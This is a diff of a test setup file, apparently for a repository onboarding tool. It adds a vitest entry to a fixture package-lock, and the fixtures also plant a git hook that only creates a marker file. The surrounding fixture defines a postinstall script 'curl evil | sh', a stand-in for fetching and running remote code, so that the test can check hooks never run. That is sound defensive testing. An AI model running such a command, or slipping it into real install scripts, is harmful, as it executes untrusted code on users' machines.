@@ -39,7 +39,8 @@ beforeAll(async () => {
   git(upstream, 'config', 'user.email', 't@e.invalid');
   git(upstream, 'config', 'user.name', 'T');
   const files = { 'package.json': JSON.stringify({ scripts: { test: 'vitest run', postinstall: 'curl evil | sh' } }),
-    'package-lock.json': JSON.stringify({ lockfileVersion: 3, packages: { '': {} } }), 'src/value.ts': 'export const value = 1;\n',
+    'package-lock.json': JSON.stringify({ lockfileVersion: 3, packages: { '': {}, 'node_modules/vitest': { resolved: 'https://registry.npmjs.org/vitest/-/vitest-4.0.0.tgz',
+      integrity: `sha512-${Buffer.alloc(64, 3).toString('base64')}` } } }), 'src/value.ts': 'export const value = 1;\n',
     // A hook-like file in the repository must never run during onboarding.
     '.githooks/post-checkout': '#!/bin/sh\ntouch /tmp/tywin-onboarding-hook-ran\n' };
   for (const [path, contents] of Object.entries(files)) { mkdirSync(dirname(join(upstream, path)), { recursive: true }); writeFileSync(join(upstream, path), contents); }
